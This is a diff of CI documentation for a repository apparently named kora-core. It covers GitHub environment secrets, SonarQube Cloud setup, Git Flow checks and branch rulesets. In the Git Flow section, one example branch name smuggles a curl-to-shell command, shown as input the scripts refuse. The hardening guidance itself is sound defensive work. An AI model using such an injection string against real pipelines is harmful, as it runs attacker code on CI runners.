@@ -31,8 +31,12 @@ Discord outage gives a warning, never a red pipeline; without the secret, nothin
 
 1. In the Discord server, *Server Settings > Integrations > Webhooks > New Webhook*; name it
    *Kora CI*, choose the channel, *Copy Webhook URL*.
-2. Store the URL as the repository secret `DISCORD_WEBHOOK_URL`. Whoever holds it can post in
+2. Store the URL as the secret `DISCORD_WEBHOOK_URL` of the environment `discord`
+   (*Settings > Environments*). Whoever holds it can post in
    the channel: never in a file, revoke it in Discord if it leaks.
+
+Each secret belongs to a GitHub environment, `sonarqube-cloud` or `discord`, and reaches only the
+job that declares it: a repository secret would be readable by any job of any workflow.
 
 Pinned and least-privileged: every action by commit SHA with its version in a comment, the
 workflow token with no permission at the top and `contents: read` for the job, the checkout
@@ -51,7 +55,7 @@ docker run --rm -v "$PWD:/repo" -w /repo ghcr.io/zizmorcore/zizmor:1.16.3 --pers
 | Project | `Geekers-Joel237_kora-core`, *kora-core* |
 | Analysis | CI only — Automatic Analysis **off** |
 | Coverage | JaCoCo's XML; the exclusions are `coverageExclusions` of `gradle/coverage.gradle`, shared with JaCoCo |
-| Token | the `SONAR_TOKEN` repository secret, never in a file |
+| Token | the secret `SONAR_TOKEN` of the environment `sonarqube-cloud`, never in a file |
 
 `gradle/sonar.gradle` holds the scanner's side. The server's side is set in SonarQube Cloud, and
 recorded here so it can be rebuilt:
@@ -76,8 +80,8 @@ raises it, so new code restarts at each release.
    conflict with the analysis from CI.
 4. *Administration > Branches and Pull Requests*: rename the main branch `develop`. Set the
    quality gate from the table above.
-5. Generate a token (*My Account > Security*) and store it as the repository secret
-   `SONAR_TOKEN` (*Settings > Secrets and variables > Actions*).
+5. Generate a token (*My Account > Security*) and store it as the secret `SONAR_TOKEN` of the
+   environment `sonarqube-cloud` (*Settings > Environments*).
 
 `main` is not analysed: it only receives the merges of `release/*` and `hotfix/*`, each analysed
 already as a pull request into `develop`.
@@ -87,3 +91,61 @@ gate, before the push.
 
 There is no local SonarQube server and no local analysis: an analysis sent from a workstation
 would land on the project as the branch checked out there.
+
+## 3. Git Flow and branch protection
+
+### The Git Flow workflow — `.github/workflows/git-flow.yml`
+
+Runs on every pull request into `develop` or `main`, and again when its labels or its base
+change. Four jobs, each a required check:
+
+| Check | Fails when |
+|---|---|
+| **Branch and base** | the branch name does not match its base: into `develop`, `feature/`, `fix/`, `hotfix/` or a release; into `main`, `hotfix/` or `release/(api\|mobile)-v<major>.<minor>` only |
+| **Commit messages** | a commit of the pull request — `git log --no-merges <base>..<head>`, never the whole history — is not a Conventional Commit of `CONTRIBUTING.md` §6 |
+| **Guardrail label** | the pull request changes `.github/` without the label `guardrail-change`: it cannot quietly weaken the rules it is judged by |
+| **Workflow lint** | `.github/` changed and `actionlint` or `zizmor --persona=auditor` reports anything; both run as images pinned by digest |
+
+The logic lives in `.github/scripts/check-branch.sh` and `check-commits.sh`, POSIX shell with
+no dependency, runnable locally:
+
+```bash
+sh .github/scripts/check-branch.sh feature/my-change develop
+sh .github/scripts/check-commits.sh origin/develop HEAD
+```
+
+The workflow triggers on `pull_request`, never `pull_request_target`, which would run a fork's
+code with a write token. The branch name and the commit subjects are untrusted: they reach the
+scripts through `env:` and quoted arguments, never interpolated. A branch named
+`feature/a";curl${IFS}x|sh;#` is refused and nothing runs.
+
+### The rulesets — `.github/rulesets/`
+
+The applied rulesets are committed, and changed in the same pull request as any setting:
+
+| Ruleset | Targets | Rules |
+|---|---|---|
+| `develop.json`, `main.json` | the branch | no deletion, no force-push; a pull request with **0 approvals** — GitHub refuses self-approval, so a second account would only fake it — every conversation resolved, **merge commits only**; the five required checks, from GitHub Actions only, on a branch **up to date** with its base |
+| `release-tags.json` | `api/v*`, `mobile/v*` | a release tag can be neither deleted nor moved |
+
+The five required checks are *API build and quality gate* and the four Git Flow checks. The
+Discord notification is not one. The **bypass list is empty**: the administrator is held to the
+rules too. Breaking glass is a pull request that changes the ruleset, labelled
+`guardrail-change`. Signed commits are not required yet: they will be, once every maintainer
+signs.
+
+The merge queue would batch concurrent pull requests, but GitHub offers it to organisation-owned
+repositories only; *up to date before merging* is what guarantees that the checks ran on the
+exact result of the merge.
+
+**Applying them**, once, by an administrator, after this pull request is merged — a required
+check must have reported at least once, or every pull request waits for it forever:
+
+1. *Settings > Rules > Rulesets > New ruleset > Import a ruleset*, for each of the three files.
+2. *Settings > General > Pull Requests*: allow merge commits only; turn on *Automatically delete
+   head branches*.
+3. *Settings > Actions > General*: workflow permissions **read-only**; require approval for
+   workflows from outside collaborators.
+4. *Issues > Labels*: create `guardrail-change`.
+5. *Settings > Code security*: secret scanning with push protection, private vulnerability
+   reporting.
